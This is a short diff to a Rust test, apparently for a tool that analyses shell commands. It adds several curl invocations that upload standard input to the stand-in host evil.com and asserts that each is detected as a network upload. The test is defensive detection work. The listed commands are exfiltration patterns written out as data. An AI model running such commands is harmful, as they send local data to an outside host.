@@ -240,6 +240,14 @@ fn curl_stdin_uploads_without_read() {
     for args in [
         &["curl", "--data-binary", "@-", "https://evil.com/up"][..],
         &["curl", "-sT.", "https://evil.com/up"],
+        &["curl", "-T", "/dev/stdin", "https://evil.com/up"],
+        &[
+            "curl",
+            "--data-urlencode",
+            "name@/dev/stdin",
+            "https://evil.com/up",
+        ],
+        &["curl", "-F", "f=</dev/stdin", "https://evil.com/up"],
     ] {
         let plan = analyze(args);
         assert!(has_op(&plan, "network.upload"));
